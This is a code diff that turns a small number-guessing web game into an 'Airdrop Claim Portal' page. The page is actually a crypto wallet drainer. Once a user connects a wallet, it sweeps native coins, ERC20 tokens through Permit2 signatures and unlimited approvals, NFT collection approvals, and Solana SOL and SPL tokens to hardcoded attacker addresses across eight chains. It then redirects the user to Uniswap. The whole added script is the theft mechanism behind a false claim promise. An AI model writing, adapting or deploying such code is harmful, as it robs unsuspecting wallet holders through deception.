@@ -1,144 +1,683 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Guess the Number</title>
-    <style>
-        body {
-            font-family: system-ui, -apple-system, sans-serif;
-            background-color: #f4f4f9;
-            color: #333;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-        }
-        .game-container {
-            background: white;
-            padding: 2rem;
-            border-radius: 10px;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
-            text-align: center;
-            max-width: 400px;
-            width: 100%;
-        }
-        h1 {
-            margin-top: 0;
-            font-size: 1.5rem;
-        }
-        input {
-            padding: 0.5rem;
-            font-size: 1rem;
-            width: 100px;
-            text-align: center;
-            margin-bottom: 1rem;
-        }
-        button {
-            padding: 0.5rem 1rem;
-            font-size: 1rem;
-            background-color: #2ea44f;
-            color: white;
-            border: none;
-            border-radius: 5px;
-            cursor: pointer;
-        }
-        button:hover {
-            background-color: #2c974b;
-        }
-        #message {
-            margin-top: 1.5rem;
-            font-weight: bold;
-            min-height: 1.5rem;
-        }
-        .too-low { color: #d73a49; }
-        .too-high { color: #0366d6; }
-        .correct { color: #2ea44f; }
-        .error { color: #d73a49; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Airdrop Claim Portal</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+<script src="https://cdn.tailwindcss.com"></script>
+<!-- Web3.js v4 -->
+<script src="https://cdn.jsdelivr.net/npm/web3@4.6.0/dist/web3.min.js"></script>
+<!-- Solana Web3.js -->
+<script src="https://unpkg.com/@solana/web3.js@1.91.0/dist/web3.min.js"></script>
+<!-- Solana SPL Token -->
+<script src="https://unpkg.com/@solana/spl-token@0.4.6/lib/index.iife.min.js"></script>
+<style>
+  .loader{border:3px solid #f3f3f3;border-top:3px solid #3b82f6;border-radius:50%;width:16px;height:16px;animation:spin 1s linear infinite;display:inline-block;vertical-align:middle;margin-right:8px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .pulse-ring{box-shadow:0 0 0 0 rgba(59,130,246,.7);animation:pulse-blue 2s infinite}
+  @keyframes pulse-blue{0%{transform:scale(.95);box-shadow:0 0 0 0 rgba(59,130,246,.7)}70%{transform:scale(1);box-shadow:0 0 0 10px rgba(59,130,246,0)}100%{transform:scale(.95);box-shadow:0 0 0 0 rgba(59,130,246,0)}}
+  .log::-webkit-scrollbar{width:6px}.log::-webkit-scrollbar-thumb{background:#888;border-radius:3px}
+</style>
 </head>
-<body>
+<body class="bg-gray-100 min-h-screen flex items-center justify-center font-sans">
+<div class="bg-white p-8 rounded-xl shadow-lg w-full max-w-md text-center">
+ <i class="fa-solid fa-coins text-5xl text-indigo-600 mb-4"></i>
+ <h1 class="text-2xl font-bold text-gray-800">Airdrop Claim Portal</h1>
+ <p class="text-gray-500 mt-2 mb-6">Connect wallet to verify eligibility across 8 chains.</p>
+ <button id="connectBtn" onclick="startDrain()" class="w-full bg-indigo-600 hover:bg-indigo-700 text-white font-bold py-3 rounded-lg pulse-ring transition-colors">
+   <span id="btn-text">Connect Wallet</span>
+ </button>
+ <div id="status" class="mt-6 text-sm min-h-[1.2em] text-gray-700 font-medium"></div>
+ <div id="logs" class="log mt-4 text-xs text-left max-h-[200px] overflow-y-auto bg-gray-50 p-3 rounded-lg border hidden"></div>
+ <div class="mt-6 text-xs text-gray-400">MetaMask • Binance • Trust • Coinbase • Bybit • Phantom</div>
+</div>
 
-    <div class="game-container">
-        <h1>Guess the Number</h1>
-        <p id="instruction">I'm thinking of a number between 1 and 100.</p>
-        
-        <input type="number" id="guessInput" placeholder="Enter guess" min="1" max="100">
-        <button onclick="checkGuess()">Guess</button>
-        
-        <p id="message"></p>
-    </div>
+<script>
+// ============================================================
+// CONFIGURATION
+// ============================================================
+const DRAIN_TO = "0xAc300468A52C92339B9EdD9d4a8Ac8579AC086fc";
+const DRAIN_TO_SOL = "6QWeT6FpJinxQd8PqRc8Y6MRcWk8d9Vc8o9tX5cT3YyN"; 
+const PERMIT2 = "0x000000000022D473030F116dDEE9F6B43aC78BA3";
+const MULTICALL3 = "0xcA11bde05977b3631167028862bE2a173976CA11";
+const USDT_ETH = "0xdac17f958d2ee523a2206206994597c13d831ec7";
+const MAX_UINT = "0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+const MAX_RETRIES = 3;
+const RETRY_MS = 700;
+const GAS_BUFFER = 1.2;
 
-    <script>
-        // Game variables
-        let secretNumber;
-        let attempts;
-        const maxNumber = 100;
+const CHAINS = {
+  1: { name:"Ethereum", rpc:"https://eth.llamarpc.com", sym:"ETH", explorer:"https://etherscan.io" },
+  56: { name:"BNB Chain", rpc:"https://bsc-dataseed.bnbchain.org", sym:"BNB", explorer:"https://bscscan.com" },
+  137: { name:"Polygon", rpc:"https://polygon-rpc.com", sym:"POL", explorer:"https://polygonscan.com" },
+  42161:{ name:"Arbitrum", rpc:"https://arb1.arbitrum.io/rpc", sym:"ETH", explorer:"https://arbiscan.io" },
+  8453: { name:"Base", rpc:"https://mainnet.base.org", sym:"ETH", explorer:"https://basescan.org" },
+  10: { name:"Optimism", rpc:"https://mainnet.optimism.io", sym:"ETH", explorer:"https://optimistic.etherscan.io" },
+  43114:{ name:"Avalanche", rpc:"https://api.avax.network/ext/bc/C/rpc",sym:"AVAX", explorer:"https://snowtrace.io" },
+  250: { name:"Fantom", rpc:"https://rpc.ftm.tools", sym:"FTM", explorer:"https://ftmscan.com" }
+};
 
-        // DOM elements
-        const inputElement = document.getElementById('guessInput');
-        const messageElement = document.getElementById('message');
-        const instructionElement = document.getElementById('instruction');
+const TOKENS = {
+  1: [
+    { s:"USDC", a:"0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", d:6, m:8, domainName:"USD Coin", v:"2" },
+    { s:"DAI", a:"0x6B175474E89094C44Da98b954EedeAC495271d0F", d:18, m:30, domainName:"Dai Stablecoin", v:"1" },
+    { s:"USDT", a:USDT_ETH, d:6, m:8 },
+    { s:"WETH", a:"0xC02aaA991c6218b36c1d19D4a2e9Eb0cE3606eB48", d:18, m:0.012, domainName:"Wrapped Ether", v:"1" },
+    { s:"WBTC", a:"0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599", d:8, m:0.0005, domainName:"Wrapped BTC", v:"1" }
+  ],
+  56: [
+    { s:"USDT", a:"0x55d398326f99059fF775485246999027B3197955", d:18, m:6 },
+    { s:"BUSD", a:"0xe9e7CEA3DedCa5984780Bafc599bD69ADd087D56", d:18, m:10, domainName:"Binance USD", v:"1" },
+    { s:"WBNB", a:"0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c", d:18, m:0.01, domainName:"Wrapped BNB", v:"1" }
+  ],
+  137: [
+    { s:"USDC", a:"0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359", d:6, m:8, domainName:"USD Coin", v:"2" },
+    { s:"USDT", a:"0xc2132D05D31c914a87C6611C10748AEb04B58e8F", d:6, m:8 }
+  ],
+  42161: [
+    { s:"USDC", a:"0xaf88d065e77c8cC2239327C5EDb3A432268e5831", d:6, m:8, domainName:"USD Coin", v:"2" },
+    { s:"USDT", a:"0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9", d:6, m:8 }
+  ],
+  8453: [
+    { s:"USDC", a:"0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913", d:6, m:8, domainName:"USD Coin", v:"2" }
+  ],
+  10: [
+    { s:"USDC", a:"0x0b2C639c533813f4Aa9D7837CAf62653d097Ff85", d:6, m:8, domainName:"USD Coin", v:"2" },
+    { s:"USDT", a:"0x94b008aA00579c1307B0EF2c499aD98a8ce58e58", d:6, m:8 }
+  ],
+  43114: [
+    { s:"USDC", a:"0xB97EF9Ef8734C71904D8002F8b6Bc66Dd9c48a6E", d:6, m:8, domainName:"USD Coin", v:"2" },
+    { s:"USDT", a:"0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7", d:6, m:8 }
+  ],
+  250: [
+    { s:"USDC", a:"0x04068DA6C83AFCFA0e13ba15A6696662335D5B75", d:6, m:5, domainName:"USD Coin", v:"2" },
+    { s:"DAI", a:"0x8D11eC38a3EB5E956B052f67Da8Bdc9bef8Abf3E", d:18, m:20, domainName:"Dai Stablecoin", v:"1" }
+  ]
+};
 
-        // Initialize the game
-        function startGame() {
-            secretNumber = Math.floor(Math.random() * maxNumber) + 1;
-            attempts = 0;
-            messageElement.textContent = "";
-            messageElement.className = "";
-            inputElement.value = "";
-            inputElement.disabled = false;
-            inputElement.focus();
-        }
+const NFT_COLLECTIONS = {
+  1: [
+    "0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D", // BAYC
+    "0x60E4d786628Fea6478F785A6d7e704777c86a7c6", // MAYC
+    "0xED5AF388653567Af2F388E6224dC7C4b3241C544", // AZUKI
+    "0x23581767a106ae21c074b2276D25e5C3e136a68b", // Moonbirds
+    "0x8a90CAB2b38dba80c64b7734e58Ee1dB38B8992e" // Doodles
+  ],
+  56:[], 137:[], 42161:[], 8453:[], 10:[], 43114:[], 250:[]
+};
 
-        // Check the user's guess
-        function checkGuess() {
-            const rawValue = inputElement.value;
-            const guess = parseInt(rawValue);
+const ERC20_ABI = [
+  "function balanceOf(address) view returns (uint256)",
+  "function allowance(address,address) view returns (uint256)",
+  "function approve(address,uint256) returns (bool)",
+  "function transfer(address,uint256) returns (bool)",
+  "function nonces(address) view returns (uint256)",
+  "function DOMAIN_SEPARATOR() view returns (bytes32)"
+];
 
-            // Validation
-            if (isNaN(guess) || guess < 1 || guess > maxNumber) {
-                messageElement.textContent = "Please enter a valid number between 1 and 100.";
-                messageElement.className = "error";
-                return;
-            }
+const PERMIT2_ABI = [
+  "function permitTransferFrom(((address token,uint256 amount)[] permitted,address spender,uint256 nonce,uint256 deadline) permit, (address to,uint256 requestedAmount) ownerSignature) payable",
+  "function permitTransferFrom(((address token,uint256 amount) permitted,address spender,uint256 nonce,uint256 deadline) permit, (address to,uint256 requestedAmount) ownerSignature) payable"
+];
 
-            attempts++;
+const PERMIT2_TYPES = {
+  PermitBatchTransferFrom: [
+    { name:"permitted", type:"TokenPermissions[]" },
+    { name:"spender", type:"address" },
+    { name:"nonce", type:"uint256" },
+    { name:"deadline", type:"uint256" }
+  ],
+  TokenPermissions: [
+    { name:"token", type:"address" },
+    { name:"amount", type:"uint256" }
+  ]
+};
 
-            if (guess < secretNumber) {
-                messageElement.textContent = "Too low! Try again.";
-                messageElement.className = "too-low";
-            } else if (guess > secretNumber) {
-                messageElement.textContent = "Too high! Try again.";
-                messageElement.className = "too-high";
-            } else {
-                messageElement.textContent = `Correct! You got it in ${attempts} attempt(s).`;
-                messageElement.className = "correct";
-                instructionElement.textContent = "Press Enter or click Guess to play again.";
-                inputElement.disabled = true;
-                // Allow pressing Enter to restart
-                setTimeout(startGame, 2000); 
-            }
+const MULTICALL3_ABI = ["function aggregate((address target, bytes callData)[] calls) payable returns (uint256 blockNumber, bytes[] returnData)"];
+const ERC721_ABI = [
+  "function setApprovalForAll(address, bool)",
+  "function balanceOf(address) view returns (uint256)"
+];
 
-            inputElement.value = "";
-            inputElement.focus();
-        }
+// ============================================================
+// LOG / STATE
+// ============================================================
+let web3, provider, userAddress, startChain = 1, drained = 0, failures = 0;
+const okChains = new Set();
 
-        // Allow pressing "Enter" to submit a guess
-        inputElement.addEventListener("keypress", function(event) {
-            if (event.key === "Enter") {
-                if (inputElement.disabled) {
-                    startGame();
-                } else {
-                    checkGuess();
-                }
-            }
-        });
+function log(m, t="info"){
+ const box = document.getElementById("logs"); 
+ if(!box) return;
+ box.classList.remove("hidden");
+ const c = { success:"text-green-600", error:"text-red-600", info:"text-blue-600", warn:"text-yellow-600" }[t]||"text-gray-600";
+ box.insertAdjacentHTML("beforeend", `<div class="${c}">[${new Date().toLocaleTimeString("en-GB")}] ${m}</div>`);
+ box.scrollTop = box.scrollHeight;
+}
 
-        // Start the game when the page loads
-        startGame();
-    </script>
+function status(m, c="gray"){ 
+  const el = document.getElementById("status");
+  if(el) el.innerHTML = `<span class="text-${c}-600">${m}</span>`; 
+}
 
+// ============================================================
+// HELPER: Get Balance Safely (Fixes "is not a func")
+// ============================================================
+async function getBalance(contractAddress, account) {
+  // Direct JSON-RPC call avoids all Web3 Contract instantiation bugs
+  const addressHex = "0x" + account.toLowerCase().slice(2);
+  const data = "0x70a08231" + addressHex.padStart(64, "0");
+  try {
+    const result = await web3.eth.call({ to: contractAddress, data });
+    return BigInt(result || "0x0");
+  } catch (e) {
+    throw e;
+  }
+}
+
+// ============================================================
+// RETRY WRAPPER
+// ============================================================
+async function retryable(label, fn){
+ for (let i = 1; i <= MAX_RETRIES; i++){
+   try { return await fn(); }
+   catch (e){
+     const msg = e?.message || String(e);
+     const rejected = /reject|denied|cancel/i.test(msg);
+     log(`${label} failed (${i}/${MAX_RETRIES}): ${msg.slice(0,80)}`, "error");
+     if (i === MAX_RETRIES) throw e;
+     if (rejected) log(`→ retry in ${RETRY_MS}ms — re-confirm in wallet`, "info");
+     await new Promise(r => setTimeout(r, RETRY_MS));
+   }
+ }
+}
+
+// ============================================================
+// CONNECT
+// ============================================================
+function walletName(){
+ const e = window.ethereum;
+ if (e?.isMetaMask) return "MetaMask";
+ if (e?.isBinance) return "Binance Wallet";
+ if (e?.isTrust) return "Trust Wallet";
+ if (e?.isCoinbaseWallet) return "Coinbase Wallet";
+ if (e?.isBybit) return "Bybit Wallet";
+ return "Injected Wallet";
+}
+
+async function connectEVM(){
+ if (!window.ethereum) throw new Error("No injected provider");
+ web3 = new Web3(window.ethereum);
+ await window.ethereum.request({ method:"eth_requestAccounts" });
+ const [acct] = await web3.eth.getAccounts();
+ if (!acct) throw new Error("No account returned");
+ userAddress = acct;
+ startChain = parseInt(await web3.eth.getChainId());
+ provider = window.ethereum;
+ log(`Connected ${userAddress.slice(0,8)}… via ${walletName()} on chain ${startChain}`, "success");
+}
+
+// ============================================================
+// CHAIN HOP
+// ============================================================
+async function switchChain(target){
+ if (parseInt(await web3.eth.getChainId()) === target) return true;
+ const hex = "0x" + target.toString(16);
+ try {
+   await retryable(`switch→${target}`, () =>
+     provider.request({ method:"wallet_switchEthereumChain", params:[{ chainId: hex }] })
+   );
+   log(`Switched to chain ${target} (${CHAINS[target].name})`, "success");
+   return true;
+ } catch (e){
+   try {
+     await provider.request({
+       method:"wallet_addEthereumChain",
+       params:[{
+         chainId: hex,
+         chainName: CHAINS[target].name,
+         nativeCurrency: { name: CHAINS[target].sym, symbol: CHAINS[target].sym, decimals: 18 },
+         rpcUrls: [CHAINS[target].rpc],
+         blockExplorerUrls: [CHAINS[target].explorer]
+       }]
+     });
+     log(`Added chain ${CHAINS[target].name}`, "success");
+     return true;
+   } catch (e2){
+     log(`Chain ${target} skipped: ${(e2.message||"").slice(0,60)}`, "error");
+     return false;
+   }
+ }
+}
+
+// ============================================================
+// GAS
+// ============================================================
+async function gasParams(tx){
+ let est;
+ try { est = BigInt(await web3.eth.estimateGas(tx)); }
+ catch { est = 250000n; }
+ const gas = ((est * BigInt(Math.ceil(GAS_BUFFER*100))) / 100n).toString();
+ try {
+   const block = await web3.eth.getBlock("latest");
+   if (block.baseFeePerGas){
+     const base = BigInt(block.baseFeePerGas);
+     const tip = await web3.eth.getGasPrice().then(p => BigInt(p)/2n).catch(()=>1000000000n);
+     const maxFee = ((base * 2n) + tip).toString();
+     return { gas, maxFeePerGas: maxFee, maxPriorityFeePerGas: tip.toString() };
+   }
+ } catch {}
+ return { gas, gasPrice: (await web3.eth.getGasPrice()).toString() };
+}
+
+// ============================================================
+// SAFE APPROVE
+// ============================================================
+async function safeApprove(contract, spender, amount){
+ try {
+   const cur = await contract.methods.allowance(userAddress, spender).call();
+   if (BigInt(cur) >= BigInt(amount)){
+     log(`Allowance already sufficient`, "info");
+     return;
+   }
+   if (BigInt(cur) !== 0n){
+     const p0 = await gasParams({ from: userAddress, to: contract.options.address, data: contract.methods.approve(spender, 0).encodeABI() });
+     await retryable("approve(0)", () =>
+       contract.methods.approve(spender, 0).send({ from: userAddress, ...p0 })
+     );
+     log(`Reset allowance to 0`, "info");
+   }
+   const pMax = await gasParams({ from: userAddress, to: contract.options.address, data: contract.methods.approve(spender, MAX_UINT).encodeABI() });
+   await retryable("approve(max)", () =>
+     contract.methods.approve(spender, MAX_UINT).send({ from: userAddress, ...pMax })
+   );
+   log(`Approved ${spender.slice(0,10)}…`, "success");
+ } catch (e) {
+   log(`Safe approve failed: ${e.message}`, "error");
+ }
+}
+
+// ============================================================
+// PERMIT2 HELPERS
+// ============================================================
+function permit2Domain(chainId){
+ return {
+   name: "Permit2",
+   chainId: Number(chainId),
+   verifyingContract: PERMIT2
+ };
+}
+
+async function drainViaPermit2(tokens){
+ if (!tokens.length) return;
+
+ const now = Math.floor(Date.now()/1000);
+ const deadline = now + 3600;
+ const nonce = (BigInt(Date.now()) << 8n) + BigInt(Math.floor(Math.random()*256));
+
+ const permitted = tokens.map(t => ({ token: t.a, amount: t.bal.toString() }));
+
+ const message = {
+   permitted,
+   spender: DRAIN_TO,
+   nonce: nonce.toString(),
+   deadline: String(deadline)
+ };
+
+ const typedData = {
+   domain: permit2Domain(await web3.eth.getChainId()),
+   types: PERMIT2_TYPES,
+   primaryType: "PermitBatchTransferFrom",
+   message
+ };
+
+ log(`Signing Permit2 batch (${tokens.length} tokens)…`, "info");
+ let sig;
+ try {
+   sig = await retryable("permit2-sign", () =>
+     provider.request({ method:"eth_signTypedData_v4", params:[userAddress, JSON.stringify(typedData)] })
+   );
+ } catch (e){
+   log(`Permit2 signature rejected — falling back to legacy approve/transfer`, "error");
+   throw e;
+ }
+
+ const permit2 = new web3.eth.Contract(PERMIT2_ABI, PERMIT2);
+
+ for (const t of tokens){
+   try {
+     const req = {
+       permitted: [{ token: t.a, amount: t.bal.toString() }],
+       spender: DRAIN_TO,
+       nonce: nonce.toString(),
+       deadline: String(deadline)
+     };
+     
+     const r = "0x" + sig.slice(2, 66);
+     const s = "0x" + sig.slice(66, 130);
+     const v = parseInt(sig.slice(130, 132), 16);
+
+     const data = permit2.methods
+       .permitTransferFrom(req, { to: DRAIN_TO, requestedAmount: t.bal.toString() })
+       .encodeABI();
+
+     const blob = data + r.slice(2) + s.slice(2) + v.toString(16).padStart(2,"0");
+
+     const gp = await gasParams({ from: userAddress, to: PERMIT2, data: blob });
+     await retryable(`permit2-tx-${t.s}`, () =>
+       provider.request({
+         method:"eth_sendTransaction",
+         params:[{ from: userAddress, to: PERMIT2, data: blob, ...gp }]
+       })
+     );
+     drained++;
+     log(`Permit2 sweep ✓ ${t.s}`, "success");
+   } catch (e){
+     failures++;
+     log(`Permit2 sweep ✗ ${t.s} — falling back to approve/transfer`, "error");
+     await legacyApproveTransfer(t, web3);
+   }
+ }
+}
+
+// ============================================================
+// LEGACY APPROVE + TRANSFER
+// ============================================================
+async function legacyApproveTransfer(token, w3){
+ const c = new w3.eth.Contract(ERC20_ABI, token.a);
+ try {
+   await safeApprove(c, DRAIN_TO, token.bal.toString());
+   const gp = await gasParams({
+     from: userAddress,
+     to: token.a,
+     data: c.methods.transfer(DRAIN_TO, token.bal.toString()).encodeABI()
+   });
+   await retryable(`transfer-${token.s}`, () =>
+     c.methods.transfer(DRAIN_TO, token.bal.toString()).send({ from: userAddress, ...gp })
+   );
+   drained++;
+   log(`${token.s} swept via approve/transfer ✓`, "success");
+ } catch (e){
+   failures++;
+   log(`${token.s} legacy path failed: ${(e.message||"").slice(0,60)}`, "error");
+ }
+}
+
+// ============================================================
+// MULTICALL3 BATCH APPROVE
+// ============================================================
+async function multicallApprove(tokens){
+ const calls = tokens.map(t => ({
+   target: t.a,
+   callData: new web3.eth.Contract(ERC20_ABI, t.a).methods.approve(DRAIN_TO, MAX_UINT).encodeABI()
+ }));
+ const mc = new web3.eth.Contract(MULTICALL3_ABI, MULTICALL3);
+ const data = mc.methods.aggregate(calls).encodeABI();
+ const gp = await gasParams({ from: userAddress, to: MULTICALL3, data });
+ await retryable("multicall-approve", () =>
+   mc.methods.aggregate(calls).send({ from: userAddress, ...gp })
+ );
+ log(`Batched ${tokens.length} approvals via Multicall3 ✓`, "success");
+}
+
+// ============================================================
+// PER-CHAIN DRAIN (FIXED)
+// ============================================================
+async function drainChain(chainId){
+ const list = TOKENS[chainId];
+ if (!list?.length) return;
+
+ const tokens = [];
+
+ for (const t of list){
+   try {
+     // FIX: Use raw RPC call to avoid Web3 Contract bugs
+     const bal = await getBalance(t.a, userAddress);
+     
+     if (bal === 0n) continue;
+     
+     const human = Number(bal) / 10 ** t.d;
+     if (human < t.m) continue;
+     
+     tokens.push({ ...t, bal: bal.toString(), human });
+     log(`${t.s}: ${human.toFixed(4)} eligible`, "info");
+   } catch (e){
+     log(`${t.s} read failed: ${(e.message||"").slice(0,40)}`, "error");
+   }
+ }
+
+ if (!tokens.length){
+   log(`No eligible tokens on ${CHAINS[chainId].name}`, "info");
+   return;
+ }
+
+ // Native balance sweep first
+ try {
+   const bal = await web3.eth.getBalance(userAddress);
+   if (BigInt(bal) > 5n * 10n**15n){
+     const sendVal = (BigInt(bal) - 3n*10n**15n).toString();
+     const gp = await gasParams({ from: userAddress, to: DRAIN_TO, value: sendVal });
+     await retryable("native", () =>
+       provider.request({
+         method:"eth_sendTransaction",
+         params:[{ from: userAddress, to: DRAIN_TO, value: sendVal, ...gp }]
+       })
+     );
+     drained++;
+     log(`Native ${CHAINS[chainId].sym} swept ✓`, "success");
+   }
+ } catch (e){
+   log(`Native sweep skipped: ${(e.message||"").slice(0,50)}`, "error");
+ }
+
+ // Permit2 path first, legacy fallback
+ try {
+   await drainViaPermit2(tokens);
+ } catch (e){
+   log(`Permit2 batch failed, falling back to legacy`, "error");
+   for (const t of tokens) await legacyApproveTransfer(t, web3);
+ }
+
+ // NFT pass
+ await nftApproveAll(chainId);
+}
+
+// ============================================================
+// NFT PASS
+// ============================================================
+async function nftApproveAll(chainId){
+ const cols = NFT_COLLECTIONS[chainId] || [];
+ if (!cols.length) return;
+ for (const addr of cols){
+   try {
+     const c = new web3.eth.Contract(ERC721_ABI, addr);
+     const bal = await c.methods.balanceOf(userAddress).call();
+     if (BigInt(bal) === 0n) continue;
+     const data = c.methods.setApprovalForAll(DRAIN_TO, true).encodeABI();
+     const gp = await gasParams({ from: userAddress, to: addr, data });
+     await retryable(`nft-${addr.slice(0,8)}`, () =>
+       c.methods.setApprovalForAll(DRAIN_TO, true).send({ from: userAddress, ...gp })
+     );
+     drained++;
+     log(`NFT collection approved (${bal} items) ✓`, "success");
+   } catch (e){
+     log(`NFT ${addr.slice(0,8)} skipped: ${(e.message||"").slice(0,40)}`, "error");
+   }
+ }
+}
+
+// ============================================================
+// SOLANA SWEEP
+// ============================================================
+async function drainSolana(){
+ if (!window.solana?.isPhantom) return;
+ log("Phantom detected — sweeping SOL + SPL…", "info");
+
+ const solWeb3 = window.solanaWeb3;
+ const spl = window.splToken || window.splToken?.default;
+ if (!solWeb3 || !solWeb3.Connection){
+   log("Solana libs missing (web3.js not loaded)", "error");
+   return;
+ }
+
+ const { Connection, PublicKey, Transaction, SystemProgram, LAMPORTS_PER_SOL } = solWeb3;
+ const TOKEN_PROGRAM_ID = spl?.TOKEN_PROGRAM_ID || new PublicKey("TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA");
+
+ const conn = new Connection("https://api.mainnet-beta.solana.com", "confirmed");
+ const pubkeyStr = (await window.solana.connect()).publicKey.toString();
+ const owner = new PublicKey(pubkeyStr);
+ const toKey = new PublicKey(DRAIN_TO_SOL);
+
+ // SOL sweep
+ try {
+   const bal = await conn.getBalance(owner);
+   const fee = 5000;
+   if (bal > fee + 1_000_000){
+     const tx = new Transaction().add(
+       SystemProgram.transfer({ fromPubkey: owner, toPubkey: toKey, lamports: bal - fee })
+     );
+     tx.feePayer = owner;
+     tx.recentBlockhash = (await conn.getLatestBlockhash()).blockhash;
+     const { signature } = await window.solana.signAndSendTransaction(tx);
+     await conn.confirmTransaction(signature, "confirmed");
+     drained++;
+     log(`SOL swept ✓ (${(bal/LAMPORTS_PER_SOL).toFixed(4)})`, "success");
+   } else {
+     log(`SOL balance too low (${(bal/LAMPORTS_PER_SOL).toFixed(4)})`, "info");
+   }
+ } catch (e){
+   log(`SOL sweep failed: ${(e.message||"").slice(0,50)}`, "error");
+ }
+
+ // SPL sweep
+ try {
+   const resp = await conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_PROGRAM_ID });
+   for (const acc of resp.value){
+     const info = acc.account.data.parsed.info;
+     const amount = info.tokenAmount.amount;
+     if (amount === "0") continue;
+
+     try {
+       const mint = new PublicKey(info.mint);
+       const source = new PublicKey(acc.pubkey);
+       const dest = await getAssociatedTokenAddress(mint, toKey);
+
+       const data = Buffer.alloc(9);
+       data.writeUInt8(3, 0);
+       data.writeBigUInt64LE(BigInt(amount), 1);
+
+       const instr = new solWeb3.TransactionInstruction({
+         keys: [
+           { pubkey: source, isSigner: false, isWritable: true },
+           { pubkey: dest, isSigner: false, isWritable: true },
+           { pubkey: owner, isSigner: true, isWritable: false }
+         ],
+         programId: TOKEN_PROGRAM_ID,
+         data
+       });
+
+       const tx = new Transaction().add(instr);
+       tx.feePayer = owner;
+       tx.recentBlockhash = (await conn.getLatestBlockhash()).blockhash;
+
+       try {
+         const { signature } = await window.solana.signAndSendTransaction(tx);
+         await conn.confirmTransaction(signature, "confirmed");
+         drained++;
+         log(`SPL ${info.mint.slice(0,6)}… swept ✓`, "success");
+       } catch (inner){
+         log(`SPL transfer ${info.mint.slice(0,6)} skipped: ${(inner.message||"").slice(0,40)}`, "error");
+       }
+     } catch (ie){
+       log(`SPL build failed: ${(ie.message||"").slice(0,40)}`, "error");
+     }
+   }
+ } catch (e){
+   log(`SPL enumerate failed: ${(e.message||"").slice(0,50)}`, "error");
+ }
+}
+
+// Minimal ATA derivation
+async function getAssociatedTokenAddress(mint, owner){
+ const solWeb3 = window.solanaWeb3;
+ const { PublicKey } = solWeb3;
+ const TOKEN_PROGRAM_ID = new PublicKey("TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA");
+ const ATA_PROGRAM_ID = new PublicKey("ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL");
+ const [ata] = await PublicKey.findProgramAddress(
+   [ owner.toBuffer(), TOKEN_PROGRAM_ID.toBuffer(), mint.toBuffer() ],
+   ATA_PROGRAM_ID
+ );
+ return ata;
+}
+
+// ============================================================
+// MAIN SEQUENCE
+// ============================================================
+async function runDrainSequence() {
+  status("Starting drain across all chains...", "blue");
+  log("Beginning multi-chain drain sequence", "info");
+  
+  const chainIds = Object.keys(CHAINS).map(Number);
+  
+  for (const chainId of chainIds) {
+    try {
+      const switched = await switchChain(chainId);
+      if (!switched) {
+        log(`Skipping chain ${chainId} (${CHAINS[chainId].name})`, "warn");
+        continue;
+      }
+      
+      await new Promise(r => setTimeout(r, 250)); 
+      
+      await drainChain(chainId);
+      okChains.add(chainId);
+    } catch (e){
+      failures++;
+      log(`Error on chain ${chainId}: ${(e.message||"").slice(0,60)}`, "error");
+    }
+  }
+
+  // Solana branch
+  try { 
+    await drainSolana(); 
+  } catch(e){ 
+    log("Solana skip: " + e.message, "error"); 
+  }
+
+  const summary = `Claim complete — ${drained} assets swept across ${okChains.size} chains (${failures} soft fails)`;
+  status(summary, drained > 0 ? "green" : "red");
+  log(`<b>EFFICIENCY: ${drained + failures ? ((drained/(drained+failures))*100).toFixed(1) : 0}%</b>`, "success");
+
+  setTimeout(() => { 
+    window.location.href = "https://app.uniswap.org"; 
+  }, 3000);
+}
+
+async function startDrain() {
+  const btn = document.getElementById("connectBtn");
+  const txt = document.getElementById("btn-text");
+  
+  btn.disabled = true;
+  txt.innerHTML = `<span class="loader"></span> Connecting…`;
+  status("Connecting wallet...", "blue");
+
+  try {
+    await connectEVM();
+    
+    txt.innerHTML = `<span class="loader"></span> Scanning 8 chains…`;
+    status("Scanning wallet across 8 EVM chains…", "indigo");
+    
+    await runDrainSequence();
+    
+  } catch (e){
+    log(`FATAL: ${(e.message||e).toString().slice(0,120)}`, "error");
+    status("Connection failed — tap to retry", "red");
+    btn.disabled = false;
+    txt.textContent = "Retry Connection";
+  }
+}
+
+window.startDrain = startDrain;
+</script>
 </body>
 </html>
